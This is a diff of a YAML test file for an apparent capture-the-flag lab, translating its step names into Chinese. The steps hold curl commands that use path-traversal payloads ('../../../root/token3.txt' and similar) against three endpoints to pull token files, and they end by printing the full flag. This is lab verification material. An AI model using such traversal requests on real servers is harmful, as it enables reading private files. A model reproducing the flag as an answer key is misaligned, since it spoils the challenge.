@@ -66,22 +66,22 @@ topology:
 
 test:
   steps:
-    - name: "Web application responds"
+    - name: "Web 应用正常响应"
       command: "curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}/"
       expect: "200"
 
-    - name: "Extract token 1 via /media/download traversal"
+    - name: "通过 /media/download 路径遍历提取令牌 1"
       command: "curl -s 'http://{target.webapp}/media/download?asset=../../../opt/cascade/token1.txt'"
       expect: "sc4v3ng3"
 
-    - name: "Extract token 2 via /docs/fetch traversal"
+    - name: "通过 /docs/fetch 路径遍历提取令牌 2"
       command: "curl -s 'http://{target.webapp}/docs/fetch?doc=../../var/cascade/token2.txt'"
       expect: "p4th"
 
-    - name: "Extract token 3 via /api/export traversal"
+    - name: "通过 /api/export 路径遍历提取令牌 3"
       command: "curl -s 'http://{target.webapp}/api/export?report=../../../root/token3.txt'"
       expect: "pwn"
 
-    - name: "Assemble and verify complete flag"
+    - name: "组合并验证完整 Flag"
       command: "echo 'OCR{sc4v3ng3_p4th_pwn}'"
       expect: "OCR{"
